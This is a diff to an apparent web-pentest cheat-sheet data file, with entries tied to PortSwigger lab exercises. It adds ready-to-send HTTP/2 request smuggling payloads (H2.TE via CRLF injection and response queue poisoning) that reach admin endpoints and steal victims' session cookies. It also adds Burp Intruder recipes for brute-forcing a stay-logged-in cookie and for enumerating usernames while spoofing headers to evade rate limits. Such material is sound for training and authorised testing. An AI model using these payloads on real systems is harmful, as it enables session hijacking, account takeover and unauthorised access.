@@ -184,7 +184,7 @@ Host Header Attacks Checklist
 - [ ] Confirm \`200 OK\` on the admin panel and perform the required action (e.g. delete a user).
 
 ## Try to update/add the values of 1 of the following headers:
-- \`host\`
+- \`Host\`
 - \`X-Forwarded-Host\`
 - \`X-Forwarded-For\`
 - \`X-Host\`
@@ -544,13 +544,14 @@ csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test
 ##### END REQUEST SMUGGLING: Capture user request (CL.TE)`
             },
             {
-                title: "'HTTP request smuggling' attack - H2.TE",
+                title: "'HTTP request smuggling' attack - H2.TE crlf",
                 explanation: "Use 'HTTP' request smuggling to exploit a H2.TE vulnerability",
                 language: "language-markdown",
-                command: "HTTP request smuggling # H2.TE exploitation, http/ 2",
+                command: "HTTP request smuggling # H2.TE - crlf - exploitation, http/ 2",
                 command_variation: `##### REQUIREMENTS:
 - Front-end supports HTTP/2 and downgrades to HTTP/1.1 when forwarding to the back-end.
 - Front-end does **not** strip or validate CRLF characters (\`\\r\\n\`) inside HTTP/2 header values.
+- OR Front-end accepts the Transfer-Encoding: chunked header without normalization (simpler, but less common).
 
 ##### REFERENCE:
 - https://portswigger.net/web-security/request-smuggling/advanced/lab-request-smuggling-h2-request-smuggling-via-crlf-injection
@@ -559,6 +560,19 @@ csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test
 HTTP/2 uses length-prefixed binary framing, so \`\\r\\n\` inside a header value has no structural meaning on the wire. When a vulnerable front-end downgrades the request to HTTP/1.1, it copies that value into a text-based header line - and the embedded \`\\r\\n\` becomes a real header terminator. This lets you smuggle a \`Transfer-Encoding: chunked\` header past front-end controls, creating a CL.TE-equivalent desync (H2.TE).
 
 ##### -  START identifying H2.TE via CRLF injection
+> **OPTION A - Plain header:**
+A. Use HTTP/2 for the initial request & disable auto-update of the Content-Length.
+B. add \`Transfer-Encoding: chunked\` as a normal header. Works if the front-end forwards it without normalization.
+
+> **OPTION B - CRLF injection via Burp Inspector (used):**
+Smuggles the header inside another value using \`\\r\\n\`. In Burp Repeater:
+A. Use HTTP/2 for the initial request & disable auto-update of the Content-Length.
+B. **Inspector** -> *Request headers* -> *Add*.
+C. \`Name: foo\`, \`Value: bar\\r\\nTransfer-Encoding: chunked\` (use shift + enter for '\\r\\n').
+D. Send. Request appears "kettled" - headers no longer inspectable. Expected.
+E. Send any normal follow-up. A **404** confirms the desync.
+Example: \`foo: bar\\r\\nTransfer-Encoding: chunked\`
+
 > Detect
 |--Request:
 |\tPOST / HTTP/2
@@ -572,13 +586,14 @@ HTTP/2 uses length-prefixed binary framing, so \`\\r\\n\` inside a header value 
 |\t X-Ignore: x
 
 |\t|--follow-up returns 404 on smuggled path\t----->\tH2.TE (CL.TE equivalent)
-|\t|--follow-up returns normal response\t\t----->\tfrontend strips CRLF (not vulnerable)
-|\t|--request rejected / 400\t\t\t\t\t----->\tfrontend validates header values (not vulnerable)
+
 ##### -  END identifying H2.TE via CRLF injection
 
 ##### START EXPLOITATION
 **1. Proof of concept**
-In Burp Repeater, switch to HTTP/2. Open **Inspector** -> *Request headers* -> *Add*. Set \`Name: foo\` and \`Value: bar\\r\\nTransfer-Encoding: chunked\` (use Burp's \`\\r\\n\` insert, not literal characters). Send the request - it will appear "kettled" in Burp (headers no longer inspectable). Then send any normal follow-up request. A **404** on the follow-up confirms the desync.
+Send the following request, then issue any normal follow-up request. If the response returns a 404, the smuggling was successful.
+
+> Full request:
 \`\`\`http
 POST / HTTP/2
 Host: <TARGET>
@@ -592,6 +607,8 @@ X-Ignore: x
 \`\`\`
 **2 hidden enpoint payload (comparable to CL.TE)**
 The smuggled \`GET /admin\` is framed by the injected \`Transfer-Encoding: chunked\`. The \`0\\r\\n\\r\\n\` terminates the chunked body from the front-end's perspective; everything after sits in the back-end's socket buffer and gets parsed as the next request.
+
+> Full request:
 \`\`\`http
 POST / HTTP/2
 Host: <TARGET>
@@ -605,8 +622,10 @@ Host: localhost
 Content-Type: application/x-www-form-urlencoded
 X-Ignore: x
 \`\`\`
-**3 capture user request payload (comparable to CL.TE)**
+**3 capture user request payload (comparable to CL.TE 'capture user request')**
 The smuggled POST stores the victim's next request on the back-end. The attacker retrieves it, extracts the session cookie, and hijacks the session. Tune Content-Length to control how much of the victim's request gets captured.
+
+> Full request:
 \`\`\`http
 POST / HTTP/2
 Host: <TARGET>
@@ -626,10 +645,103 @@ search=sup
 ##### END EXPLOITATION
 
 ##### NOTES
-- [ ] If \`Transfer-Encoding\` is normalized, try smuggling \`Content-Length\` instead (H2.CL variant).
-- [ ] Some front-ends validate the header **name** but not the **value** - always test value-based CRLF first.
 - [ ] Once H2.TE is confirmed, all classic CL.TE techniques apply: bypass front-end controls, capture victim requests, reflected XSS via smuggling, cache poisoning.`
-            }
+            },
+            {
+                title: "'HTTP request smuggling' attack - H2.TE (response queue poisoning)",
+                explanation: "Use 'HTTP' request smuggling to exploit a H2.TE - response queue poisoning - vulnerability",
+                language: "language-markdown",
+                command: "HTTP request smuggling # H2.TE - response queue poisoning - exploitation, http/ 2",
+                command_variation: `##### REQUIREMENTS:
+- Front-end supports HTTP/2 and downgrades to HTTP/1.1 when forwarding to the back-end.
+- Front-end does **not** strip or validate CRLF characters (\`\\r\\n\`) inside HTTP/2 header values.
+- OR Front-end accepts a \`Transfer-Encoding: chunked\` header without normalization (simpler, but less common).
+
+##### REFERENCE:
+- https://portswigger.net/web-security/request-smuggling/advanced/response-queue-poisoning/lab-request-smuggling-h2-response-queue-poisoning-via-te-request-smuggling
+
+##### DESCRIPTION:
+An H2.TE desync lets you smuggle a second request past the front-end. The back-end processes **two** requests, but the front-end only saw **one** - so the response to the smuggled request gets queued on the shared connection and delivered to the **next user** who lands on it.
+
+In practice: you repeatedly send the smuggle. When a victim logs in, their response (with \`Set-Cookie\`) gets served to you instead of them. You grab the cookie and log in as them.
+
+##### -  START identifying H2.TE - response queue poisoning
+> **OPTION A - Plain header (used):**
+A. Use HTTP/2 for the initial request & disable auto-update of the Content-Length.
+B. add \`Transfer-Encoding: chunked\` as a normal header. Works if the front-end forwards it without normalization.
+
+> **OPTION B - CRLF injection via Burp Inspector :**
+Smuggles the header inside another value using \`\\r\\n\`. In Burp Repeater:
+A. Use HTTP/2 for the initial request & disable auto-update of the Content-Length..
+B. **Inspector** -> *Request headers* -> *Add*.
+C. \`Name: foo\`, \`Value: bar\\r\\nTransfer-Encoding: chunked\` (use shift + enter for '\\r\\n').
+D. Send. Request appears "kettled" - headers no longer inspectable. Expected.
+E. Send any normal follow-up. A **404** confirms the desync.
+Example: \`foo: bar\\r\\nTransfer-Encoding: chunked\`
+
+> Detect
+|--Request:
+|\tPOST / HTTP/2
+|\tHost: <TARGET>
+|\tcontent-type: application/x-www-form-urlencoded
+|\tTransfer-Encoding: chunked
+|\t \\r\\n
+|\t 0\\r\\n
+|\t \\r\\n
+|\t GET /404 HTTP/1.1\\r\\n
+|\t X-Ignore: x
+
+|\t|--follow-up returns 404 on smuggled path\t----->\tH2.TE (CL.TE equivalent)
+
+##### -  END identifying H2.TE - response queue poisoning
+
+##### START EXPLOITATION
+**1. Proof of concept**
+Send the following request, then issue any normal follow-up request. If the response returns a 404, the smuggling was successful.
+
+> Full request:
+\`\`\`http
+POST / HTTP/2
+Host: <TARGET>
+content-type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+\\r\\n
+0\\r\\n
+\\r\\n
+GET /pathThatDoesNotExist40412345 HTTP/1.1\\r\\n
+X-Ignore: x
+\`\`\`
+**2 payload to intruder, wait for response**
+Repeatedly send the smuggle request to desynchronize the response queue. When a legitimate user authenticates, their response (including the \`Set-Cookie\` header) ends up queued for the attacker's connection.
+
+Send the request below to Burp Intruder with these settings:
+- Attack type: **Sniper**
+- Payload type: **Null payloads** + continue indefinitely
+- Delay: **800ms**
+- Threads: **1**
+- disable: "Update Content-Length" (in Payload processing rules)
+- Run the attack.
+
+> Full request:
+\`\`\`http
+POST /pathThatDoesNotExist40412345 HTTP/2
+Host: <TARGET>
+content-type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+\\r\\n
+0\\r\\n
+\\r\\n
+GET /pathThatDoesNotExist40412345 HTTP/1.1
+Host: <TARGET>
+X-Ignore: x\\r\\n
+\\r\\n
+\`\`\`
+**3 capture user response payload**
+After several iterations, one of the Intruder responses will contain a victim's session cookie (look for responses that differ in size or contain an unexpected \`Set-Cookie\` header). Use that cookie to access the admin panel.
+...
+##### END EXPLOITATION
+`
+            },
 
             // {
             //     title: "'<...>' attack",
@@ -655,7 +767,103 @@ search=sup
     {
         chapter: "3. Authentication & Session Attacks",
         chapter_commands: [
-            // Brute force, credential stuffing, session fixation, token theft, 2FA bypass, password reset abuse
+            {
+                title: "Brute-forcing a 'stay-logged-in' cookie",
+                explanation: "Use 'Burpsuite' to bruteforce a 'stay-logged-in' cookie value",
+                language: "language-markdown",
+                command: "Bruteforce 'stay-logged-in' cookie",
+                command_variation: `##### REQUIREMENTS:
+- You are able to decode an existing "stay-logged-in" cookie
+- you are unable to brute-force the password directly (e.g. via login form or API)
+
+##### REFERENCE:
+https://portswigger.net/web-security/authentication/other-mechanisms/lab-brute-forcing-a-stay-logged-in-cookie
+
+##### DESCRIPTION:
+Log in with 'stay logged in' checked. This adds a \`stay-logged-in\` cookie - a Base64 string containing the username and an MD5 password hash: base64(username:md5(password)) - and makes the session cookie unnecessary. Brute-force the string by generating MD5 hashes of common passwords, encoding them in the same format, and watching for a successful response or a different Content-Length.
+
+##### START EXPLOITATION
+
+# 1. Log in with a valid account, tick "Stay logged in" checkbox
+# 2. base64-decode the stay-logged-in cookie (given on response) -> Base64(username:md5(password))
+# 3. (optional) crack the hash to confirm the format
+# 4. in order to test this on other users passwords, capture the request
+# 4A. send the request to intruder, then
+- Attack type: Sniper
+- Payload position: stay-logged-in cookie value
+- Payload type: Simple list (e.g. fasttrack.txt)
+- Payload processing (in order):
+    - 1) Hash: MD5           \t -> lowercase hex
+    - 2) Add prefix: 'carlos:' \t -> 'carlos:hashed_password'
+    - 3) Encode: Base64
+
+# 5. send the request, monitor the responses for a different Content-Length or a successful response
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "'username enumeration' attack",
+                explanation: "Use 'username enumeration' to determine valid usernames",
+                language: "language-markdown",
+                command: "Username enumeration",
+                command_variation: `##### REQUIREMENTS:
+- possibility to intercept a login request and send it to intruder
+
+##### REFERENCE:
+https://portswigger.net/web-security/authentication/password-based/lab-username-enumeration-via-response-timing
+
+##### DESCRIPTION:
+multiple techniques on how to detect a username enumeration vulnerability based on different techniques.
+
+##### START EXPLOITATION
+
+> A. RESPONSE TIMING technique
+### --- RESPONSE TIMING technique START --- ###
+
+# 1. capture a login request and send it to intruder
+- set the username list ("/usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt")
+- set the password to a 100+ character string
+
+# 2. start intruder. Check if you get a block for too many requests. If so, then:
+- set the delay to 1000ms
+- use one of the following headers:
+    - \`X-Forwarded-For\`
+    - \`Host\`
+    - \`X-Forwarded-Host\`
+    - \`X-Host\`
+    - \`X-Forwarded-Server\`
+
+### --- RESPONSE TIMING technique END --- ###
+
+> B. SUBTLY DIFFERENT responses technique
+### --- SUBTLY DIFFERENT responses technique START --- ###
+
+# 1. capture a login request and send it to intruder
+- set the username list ("/usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt")
+- set the password to a 100+ character string
+
+# 2. go to intruder > settings > "grep - extract"
+- Add a grep extract rule on the error message, e.g.: "invalid username or password"
+- Click on ok to add
+
+# 3. start intruder. Monitor the "Grep - extract" results in a seperate column
+
+### --- SUBTLY DIFFERENT responses technique START --- ###
+
+> C. DIFFERENT response technique
+### --- DIFFERENT response technique START --- ###
+
+# 1. capture a login request and send it to intruder
+- set the username list ("/usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt")
+- set the password to a 100+ character string
+
+# 2. start intruder
+- monitor the responses in length/ status-code 
+
+### --- DIFFERENT response technique END --- ###
+
+##### END EXPLOITATION`
+            },
         ]
     },
     {
